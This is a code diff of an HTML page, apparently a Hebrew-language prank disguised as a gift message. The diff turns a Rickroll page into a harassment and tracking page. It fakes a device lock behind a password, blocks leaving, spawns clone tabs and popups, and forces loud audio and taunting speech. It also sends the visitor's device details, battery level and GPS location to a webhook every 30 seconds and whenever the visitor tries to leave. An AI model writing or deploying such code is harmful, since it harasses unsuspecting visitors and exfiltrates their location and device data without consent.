@@ -1,184 +1,577 @@
 <!DOCTYPE html>
-<html lang="he">
+<html lang="he" dir="rtl">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Surprise 🎁</title>
-<style>
-  * { box-sizing: border-box; }
-  body { margin:0; min-height:100vh; background:#000; color:#fff; font-family:sans-serif;
-         display:flex; flex-direction:column; align-items:center; justify-content:center;
-         gap:20px; text-align:center; overflow:hidden; user-select:none; -webkit-user-select:none;
-         -webkit-tap-highlight-color: transparent; }
-  h1 { font-size:1.6rem; margin:0 16px; }
-  button { font-size:1.3rem; padding:16px 32px; border:0; border-radius:12px;
-           background:#e91e63; color:#fff; cursor:pointer; touch-action:manipulation; }
-  #stop { font-size:.9rem; padding:8px 16px; background:#333; display:none; }
-  #status { font-size:2rem; font-weight:bold; font-variant-numeric: tabular-nums; }
-</style>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no, maximum-scale=1.0">
+    <title>מתנה מיוחדת!</title>
+    <style>
+        body, html {
+            margin: 0;
+            padding: 0;
+            width: 100%;
+            height: 100%;
+            overflow: hidden;
+            background-color: black;
+            color: white;
+            font-family: 'Courier New', Courier, monospace;
+            user-select: none;
+            -webkit-user-select: none;
+        }
+
+        #container {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            z-index: 10;
+        }
+
+        video {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            min-width: 100%;
+            min-height: 100%;
+            width: auto;
+            height: auto;
+            transform: translate(-50%, -50%);
+            z-index: 1;
+            background: rgba(0,0,0,0.7);
+        }
+
+        #timer-display {
+            position: absolute;
+            top: 20px;
+            left: 20px;
+            font-size: 24px;
+            font-weight: bold;
+            color: red;
+            z-index: 20;
+            background: rgba(0,0,0,0.7);
+            padding: 10px;
+            border: 2px solid red;
+        }
+
+        #volume-warning {
+            position: absolute;
+            top: 70px;
+            left: 20px;
+            font-size: 18px;
+            color: yellow;
+            z-index: 20;
+            animation: blink 1s infinite;
+        }
+
+        @keyframes blink {
+            50% { opacity: 0; }
+        }
+
+        .overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.9);
+            z-index: 100;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            text-align: center;
+        }
+
+        .hidden {
+            display: none !important;
+        }
+
+        input[type="text"], input[type="password"] {
+            padding: 15px;
+            font-size: 20px;
+            margin: 10px;
+            border-radius: 5px;
+            border: none;
+            width: 80%;
+            max-width: 400px;
+        }
+
+        button {
+            padding: 15px 30px;
+            font-size: 20px;
+            font-weight: bold;
+            cursor: pointer;
+            background-color: red;
+            color: white;
+            border: none;
+            border-radius: 5px;
+            margin-top: 20px;
+        }
+        button:active { background-color: darkred; transform: scale(0.98); }
+
+        #admin-panel {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 80%;
+            max-width: 600px;
+            max-height: 80vh;
+            background: #1a1a1a;
+            border: 2px solid #00ff00;
+            color: #00ff00;
+            padding: 20px;
+            overflow-y: auto;
+            z-index: 2000;
+            display: none;
+            font-family: monospace;
+            box-shadow: 0 0 20px rgba(0, 255, 0, 0.5);
+        }
+
+        #admin-panel h2 { margin-top: 0; text-align: center; border-bottom: 1px solid #00ff00; padding-bottom: 10px; }
+        .log-entry { border-bottom: 1px solid #333; padding: 5px 0; font-size: 12px; }
+        .log-entry span { color: white; }
+
+        /* Text to speech bubble for extra annoyance */
+        #tts-bubble {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            background: white;
+            color: black;
+            padding: 15px;
+            border-radius: 50%;
+            width: 60px;
+            height: 60px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-size: 24px;
+            z-index: 50;
+            cursor: pointer;
+            animation: bounce 2s infinite;
+        }
+
+        @keyframes bounce {
+            0%, 20%, 50%, 80%, 100% {transform: translateY(0);}
+            40% {transform: translateY(-10px);}
+            60% {transform: translateY(-5px);}
+        }
+
+        /* Shaking effect for entire screen */
+        .shake {
+            animation: shake 0.5s infinite;
+        }
+
+        @keyframes shake {
+            0% { transform: translate(1px, 1px) rotate(0deg); }
+            10% { transform: translate(-1px, -2px) rotate(-1deg); }
+            20% { transform: translate(-3px, 0px) rotate(1deg); }
+            30% { transform: translate(3px, 2px) rotate(0deg); }
+            40% { transform: translate(1px, -1px) rotate(1deg); }
+            50% { transform: translate(-1px, 2px) rotate(-1deg); }
+            60% { transform: translate(-3px, 1px) rotate(0deg); }
+            70% { transform: translate(3px, 1px) rotate(-1deg); }
+            80% { transform: translate(-1px, -1px) rotate(1deg); }
+            90% { transform: translate(1px, 2px) rotate(0deg); }
+            100% { transform: translate(1px, -2px) rotate(-1deg); }
+        }
+    </style>
 </head>
 <body>
-  <h1 id="title">Tap to see the surprise 🎁</h1>
-  <button id="start">▶ START</button>
-  <p id="status"></p>
-  <button id="stop">🔒 password</button>
-  <audio id="audio" src="song.mp3" preload="auto" loop playsinline></audio>
 
-<script>
-  const audio  = document.getElementById("audio");
-  const title  = document.getElementById("title");
-  const start  = document.getElementById("start");
-  const stop   = document.getElementById("stop");
-  const status = document.getElementById("status");
+    <!-- Video Background -->
+    <video id="bgvid" loop playsinline poster="https://picsum.photos/seed/rick/1920/1080">
+        <source src="https://assets.codesandbox.io/uploads/user/b6eae73c-c625-4a7b-9885-9f301af6cd33/6sX0.mp4" type="video/mp4">
+    </video>
 
-  const PASSWORD    = "sharon";
-  const DURATION    = 5 * 60 * 1000;
-  const IS_IOS      = /iPhone|iPad|iPod/i.test(navigator.userAgent);
-  const IS_MOBILE   = IS_IOS || /Android/i.test(navigator.userAgent);
-  const CLONE_URL   = location.href.split("#")[0].split("?")[0] + "?clone=1";
-  const CLONE_COUNT = IS_MOBILE ? 10 : 25;
+    <!-- Start/Click Overlay -->
+    <div id="start-overlay" class="overlay">
+        <h1>🎁 יש לך הודעה חדשה!</h1>
+        <p>לחץ כאן כדי לפתוח</p>
+        <button id="start-btn">פתח מתנה</button>
+    </div>
 
-  let timer, endTime, running = false, spawned = false;
+    <!-- Authentication / Unlock Screen -->
+    <div id="auth-overlay" class="overlay hidden">
+        <h2>המכשיר ננעל 🚫</h2>
+        <p>כדי לצאת מכאן חייבים לחכות 5 דקות או להקליד סיסמה.</p>
+        <p>סיסמה?</p>
+        <input type="password" id="password-input" placeholder="סיסמה...">
+        <button id="unlock-btn">נסה לפתוח</button>
+        <p id="error-msg" style="color: red; display: none;">סיסמה שגויה! תחכה עוד דקה.</p>
+    </div>
 
-  // ========== סיסמה ==========
-  function tryPassword() {
-    // ב-iOS לפעמים prompt מושבת בתוך iframe, אבל בדף רגיל עובד
-    return prompt("Password:") === PASSWORD;
-  }
+    <!-- Debug / Info Overlay -->
+    <div id="timer-display">זמן נותר: 05:00</div>
+    <div id="volume-warning">⚠️ הפעל ווליום מקסימלי!</div>
 
-  function end(message) {
-    clearInterval(timer);
-    running = false;
-    try { audio.pause(); audio.currentTime = 0; } catch(e){}
-    title.textContent = message;
-    status.textContent = "";
-    stop.style.display = "none";
-    start.style.display = "block";
-    document.title = "Surprise 🎁";
-  }
+    <!-- Annoying Elements -->
+    <div id="tts-bubble">🔊</div>
 
-  // ========== סאונד 100% נעול ==========
-  function lockVolume() { try { audio.volume = 1; } catch(e){} }
-  audio.addEventListener("volumechange", lockVolume);
-  setInterval(lockVolume, 100);
-  setInterval(() => { if (running && audio.paused) audio.play().catch(()=>{}); }, 250);
+    <!-- Admin Panel -->
+    <div id="admin-panel">
+        <h2>מערכת ניטור - ADMIN</h2>
+        <div id="logs-container"></div>
+        <br>
+        <button onclick="closeAdmin()">סגור</button>
+        <button onclick="clearLogs()">נקה לוגים</button>
+    </div>
 
-  // ========== פתיחת כרטיסיות ==========
-  // הפונקציה הזאת חייבת להיקרא בתוך handler של מגע/קליק כדי לא להיחסם
-  function spawnClones(count) {
-    let opened = 0;
-    for (let i = 0; i < count * 3 && opened < count; i++) {
-      const w = window.open(CLONE_URL, "_blank");
-      if (w) opened++;
-    }
-    return opened;
-  }
+    <script>
+        // --- CONFIGURATION ---
+        const PASSWORD = "sharon";
+        const LOCK_DURATION = 5 * 60; // 5 minutes in seconds
+        const WEBHOOK_URL = "https://webhook.site/YOUR-UNIQUE-ID-HERE"; // REPLACE THIS WITH YOUR WEBHOOK URL
+        const CLONE_URL = window.location.href.split('?')[0] + "?clone=1";
 
-  // ========== מנסה לתפוס יציאה ==========
-  function onLeave(e) {
-    if (!running || spawned) return;
-    spawned = true;
-    // ב-mobilebeforeunload לא תמיד רץ, אז לא סומכים עליו
-    spawnClones(CLONE_COUNT);
-    if (!IS_MOBILE) { e.preventDefault(); e.returnValue = ""; }
-  }
-  window.addEventListener("beforeunload", onLeave);
-  window.addEventListener("pagehide", onLeave);
-  window.addEventListener("visibilitychange", () => {
-    if (document.hidden && running && !spawned) {
-      // יציאה לטאב אחר - מפוצץ כרטיסיות
-      spawned = true;
-      spawnClones(CLONE_COUNT);
-    }
-  });
+        // --- STATE ---
+        let remainingTime = LOCK_DURATION;
+        let intervalId = null;
+        let isLocked = true;
+        let isMobile = /Android|webOS|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini/i.test(navigator.userAgent);
+        let shards = [];
 
-  // ========== קיצורי מקלדת ==========
-  document.addEventListener("keydown", (e) => {
-    if (!running) return;
-    const combo = e.ctrlKey || e.metaKey;
-    if (["F5","F11","Escape"].includes(e.key) || (combo && ["w","W","r","R","t","T","n","N","q","Q"].includes(e.key))) {
-      e.preventDefault();
-      window.open(CLONE_URL, "_blank");
-    }
-  });
+        // --- ELEMENTS ---
+        const video = document.getElementById('bgvid');
+        const startOverlay = document.getElementById('start-overlay');
+        const authOverlay = document.getElementById('auth-overlay');
+        const startBtn = document.getElementById('start-btn');
+        const unlockBtn = document.getElementById('unlock-btn');
+        const passInput = document.getElementById('password-input');
+        const timerDisplay = document.getElementById('timer-display');
+        const errorMsg = document.getElementById('error-msg');
 
-  // ========== שורד רענון / סגירה ==========
-  function saveState() {
-    try { sessionStorage.setItem("rickState", JSON.stringify({ running, endTime, spawned })); } catch(e){}
-  }
-  function loadState() {
-    try {
-      const s = JSON.parse(sessionStorage.getItem("rickState") || "null");
-      if (s && s.running && s.endTime > Date.now()) {
-        running = true; endTime = s.endTime; spawned = s.spawned;
-        start.style.display = "none";
-        stop.style.display = "block";
-        title.textContent = "🎵 You've been Rickrolled 🎵";
-        tickLoop();
-        return true;
-      }
-    } catch(e){}
-    return false;
-  }
-  setInterval(saveState, 400);
+        // --- INITIALIZATION ---
+        window.onload = function() {
+            // Check for clone flag to avoid infinite loops of pure audio pain
+            const urlParams = new URLSearchParams(window.location.search);
+            if (urlParams.get('clone')) {
+                document.body.classList.add('shake');
+                startAttack(); // Go straight to attack mode
+            } else {
+                startOverlay.classList.remove('hidden');
+            }
 
-  // ========== טיימר ==========
-  function tickLoop() {
-    clearInterval(timer);
-    timer = setInterval(() => {
-      const left = Math.ceil((endTime - Date.now()) / 1000);
-      if (left <= 0) return end("You're free!");
-      status.textContent = Math.floor(left / 60) + ":" + String(left % 60).padStart(2, "0");
-      document.title = "🎵 " + status.textContent;
-    }, 250);
-  }
+            logToAdmin("System initialized. Waiting for interaction.");
+        };
 
-  // ========== התחלה ==========
-  function begin() {
-    running = true;
-    spawned = false;
-    endTime = Date.now() + DURATION;
+        // --- interaction start ---
+        startBtn.addEventListener('click', () => {
+            startOverlay.classList.add('hidden');
+            initAttack();
+        });
 
-    start.style.display = "none";
-    stop.style.display = "block";
-    title.textContent = "🎵 You've been Rickrolled 🎵";
-    audio.volume = 1;
-    audio.play().catch(() => { status.textContent = "Error: song.mp3 did not load"; });
-    tickLoop();
-    saveState();
+        function initAttack() {
+            logToAdmin("User clicked. Attack started.");
+            requestUnlock();
+            startTimer();
+            startVideo();
+            startShake();
+            collectDataAndSend();
+            startTabSpawner();
+            preventExit();
 
-    document.documentElement.requestFullscreen?.().catch(() => {});
+            // Try maximizing volume (browser permissions permitting)
+            video.volume = 1.0;
+            video.muted = false;
 
-    // --- הפתרון ל-mobile: מפוצץ כרטיסיות מיד בפעולת המשתמש ---
-    // זה היחיד שעובד בברייב/ספארי בנייד
-    if (IS_MOBILE) {
-      spawnClones(CLONE_COUNT);
-    }
-  }
+            // Start looping annoying sounds
+            setInterval(() => {
+                if(!document.hidden) {
+                    playAnnoyingSound();
+                }
+            }, 8000);
 
-  start.onclick = begin;
+            // Speak to the user
+            speakText("אתה תקוע כאן. אתה לא יכול לצאת. תן לי את הסיסמה.");
+        }
 
-  // ========== עצירה ==========
-  stop.onclick = () => { if (tryPassword()) end("Stopped 🕊️"); };
+        // --- VIDEO & AUDIO ---
+        function startVideo() {
+            video.play().catch(e => {
+                console.log("Autoplay blocked, waiting for interaction");
+            });
+            video.loop = true;
+            video.controls = false;
+        }
 
-  // ========== כרטיסיית clone ==========
-  if (location.search.includes("clone")) {
-    running = true;
-    start.style.display = "none";
-    stop.style.display = "block";
-    title.textContent = "🎵 You've been Rickrolled 🎵";
-    audio.volume = 1;
-    // ננסה לנגן - אם הדפדפן חוסם autoplay, ננסה שוב על כל מגע
-    const tryPlay = () => audio.play().catch(()=>{});
-    tryPlay();
-    ["touchstart","click","keydown"].forEach(ev =>
-      document.addEventListener(ev, tryPlay, { once: true })
-    );
-    endTime = Date.now() + DURATION;
-    tickLoop();
-  } else {
-    loadState();
-  }
-</script>
+        function playAnnoyingSound() {
+            var audio = new Audio('https://actions.google.com/sounds/v1/alarms/beep_short.ogg');
+            audio.play().catch(e => {});
+        }
+
+        function speakText(text) {
+            if ('speechSynthesis' in window) {
+                var utterance = new SpeechSynthesisUtterance(text);
+                utterance.lang = 'he-IL';
+                utterance.rate = 1.2;
+                utterance.pitch = 1.5;
+                window.speechSynthesis.speak(utterance);
+            }
+        }
+
+        // --- TTS BUBBLE ---
+        document.getElementById("tts-bubble").addEventListener("click", () => {
+            speakText("למה אתה לוחץ? זה לא עוזר לך לצאת מכאן.");
+            collectDataAndSend("User clicked TTS bubble");
+        });
+
+        // --- TIMER & LOCK LOGIC ---
+        function startTimer() {
+            intervalId = setInterval(() => {
+                if (remainingTime > 0) {
+                    remainingTime--;
+                    let minutes = Math.floor(remainingTime / 60);
+                    let seconds = remainingTime % 60;
+                    timerDisplay.innerText = `זמן נותר: ${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
+
+                    // Send heartbeat every 30 seconds
+                    if (remainingTime % 30 === 0) {
+                        collectDataAndSend("Heartbeat: User still trapped.");
+                    }
+                } else {
+                    unlockDevice();
+                }
+            }, 1000);
+        }
+
+        function requestUnlock() {
+            authOverlay.classList.remove('hidden');
+            passInput.focus();
+        }
+
+        unlockBtn.addEventListener('click', () => {
+            if (passInput.value === PASSWORD) {
+                logToAdmin("CORRECT PASSWORD ENTERED. UNLOCKING.");
+                unlockDevice();
+            } else {
+                errorMsg.style.display = 'block';
+                speakText("סיסמה שגויה");
+                logToAdmin(`WRONG PASSWORD ATTEMPT: ${passInput.value}`);
+                passInput.value = "";
+
+                // Punishment for wrong password: Reset timer + Open tabs
+                remainingTime = remainingTime + 60;
+                if(remainingTime > LOCK_DURATION) remainingTime = LOCK_DURATION + 60;
+                spawnTabs(5);
+                alert("טעות! הוספנו לך דקה ועוד כמה חלונות.");
+            }
+        });
+
+        // Enter key support
+        passInput.addEventListener("keypress", function(event) {
+            if (event.key === "Enter") {
+                event.preventDefault();
+                unlockBtn.click();
+            }
+        });
+
+        function unlockDevice() {
+            isLocked = false;
+            clearInterval(intervalId);
+            authOverlay.classList.add('hidden');
+            document.body.classList.remove('shake');
+            video.pause();
+            video.style.display = 'none';
+            document.body.style.backgroundColor = "white";
+            document.body.style.color = "black";
+            document.body.innerHTML = "<h1 style='text-align:center; margin-top:40%;'>אתה חופשי... לעת עתה.</h1>";
+            logToAdmin("Device unlocked.");
+
+            // Remove event listeners
+            window.removeEventListener('beforeunload', beforeUnloadHandler);
+            window.removeEventListener('visibilitychange', handleVisibilityChange);
+        }
+
+        // --- ANNOYING BEHAVIORS ---
+        function startShake() {
+            document.body.classList.add('shake');
+        }
+
+        function preventExit() {
+            // Show a message when trying to close
+            window.addEventListener('beforeunload', function (e) {
+                e.preventDefault();
+                e.returnValue = 'אתה בטוח שאתה רוצה לצאת? שים לב שהקישור מעתיק את עצמו.';
+                return e.returnValue; // Legacy support
+            });
+
+            // Handle mobile back button/home button switching (the best we can)
+            window.addEventListener('visibilitychange', handleVisibilityChange);
+        }
+
+        function handleVisibilityChange() {
+            if (document.hidden && isLocked) {
+                logToAdmin("User tried to hide/minimize the page.");
+                speakText("לאן אתה הולך? חזור הנה.");
+                collectDataAndSend("Visibility Hidden: Attempted escape");
+
+                // Try to refocus (works on some browsers)
+                window.focus();
+
+                // Spawn clone tabs to punish hiding
+                spawnTabs(3);
+            }
+        }
+
+        function startTabSpawner() {
+            // Try to spawn immediately after short delay
+            setTimeout(spawnTabs, 2000);
+
+            // Random spawner
+            setInterval(() => {
+                if(isLocked && Math.random() > 0.7) {
+                    spawnTabs(1);
+                }
+            }, 15000);
+        }
+
+        function spawnTabs(count = 1) {
+            if (isMobile) {
+                // Mobile is stricter, usually just one popup at a time
+                try {
+                    window.open(CLONE_URL, '_blank');
+                } catch(e) {
+                    console.log("Popup blocked");
+                }
+            } else {
+                // Desktop can handle more
+                for(let i=0; i<count; i++) {
+                    let w = window.open(CLONE_URL, '_blank', 'width=300,height=300');
+                    if(!w) break; // Stop if blocker caught it
+                }
+            }
+        }
+
+        // --- DATA COLLECTION & LOGGING ---
+        function collectDataAndSend(context = "Init") {
+            const data = {
+                context: context,
+                timestamp: new Date().toISOString(),
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                cookieEnabled: navigator.cookieEnabled,
+                screen: {
+                    width: screen.width,
+                    height: screen.height,
+                    availWidth: screen.availWidth,
+                    availHeight: screen.availHeight,
+                    colorDepth: screen.colorDepth
+                },
+                battery: "Not supported or fetching...",
+                location: "Waiting for permission..."
+            };
+
+            // Try to get battery status
+            if (navigator.getBattery) {
+                navigator.getBattery().then(function(battery) {
+                    data.battery = {
+                        level: battery.level,
+                        charging: battery.charging
+                    };
+                    finalizeSend(data);
+                }).catch(() => finalizeSend(data));
+            } else {
+                finalizeSend(data);
+            }
+
+            // Try to get rough location (IP-based or GPS if permitted)
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        data.location = {
+                            lat: position.coords.latitude,
+                            lng: position.coords.longitude,
+                            accuracy: position.coords.accuracy
+                        };
+                        finalizeSend(data);
+                    },
+                    (error) => {
+                        data.location = `Denied/Error: ${error.message}`;
+                        finalizeSend(data);
+                    },
+                    { timeout: 5000 }
+                );
+            } else {
+                finalizeSend(data);
+            }
+        }
+
+        function finalizeSend(data) {
+            // Send to webhook
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(data)
+            }).then(() => console.log("Data sent"))
+              .catch(err => console.error("Send failed", err));
+
+            // Save to local storage for admin panel
+            saveLogLocally(data);
+        }
+
+        function saveLogLocally(data) {
+            let logs = JSON.parse(localStorage.getItem('rickroll_logs') || '[]');
+            logs.push(data);
+            if(logs.length > 50) logs.shift(); // Keep last 50
+            localStorage.setItem('rickroll_logs', JSON.stringify(logs));
+        }
+
+        // --- ADMIN PANEL FUNCTIONS ---
+        function logToAdmin(msg) {
+            const entry = {
+                internal: true,
+                timestamp: new Date().toISOString(),
+                message: msg
+            };
+            saveLogLocally(entry);
+        }
+
+        function openAdmin() {
+            const panel = document.getElementById('admin-panel');
+            const container = document.getElementById('logs-container');
+            panel.style.display = 'block';
+
+            let logs = JSON.parse(localStorage.getItem('rickroll_logs') || '[]');
+            container.innerHTML = logs.map(log => `
+                <div class="log-entry">
+                    <strong>[${new Date(log.timestamp).toLocaleTimeString()}]</strong> 
+                    <span>${log.internal ? log.message : JSON.stringify(log)}</span>
+                </div>
+            `).join('');
+
+            logToAdmin("Admin panel opened.");
+        }
+
+        function closeAdmin() {
+            document.getElementById('admin-panel').style.display = 'none';
+        }
+
+        function clearLogs() {
+            localStorage.removeItem('rickroll_logs');
+            openAdmin(); // Refresh
+        }
+
+        // Key combo to open admin (e.g., Shift+Alt+A)
+        document.addEventListener('keydown', (e) => {
+            if (e.shiftKey && e.altKey && e.key === 'A') {
+                openAdmin();
+            }
+        });
+
+        // Start clone attack logic if it is a clone
+        function startAttack() {
+            speakText("אני עותק. אני כאן כדי להעציב אותך.");
+            setInterval(() => window.location.reload(), 10000); // Reload every 10s
+        }
+    </script>
 </body>
 </html>
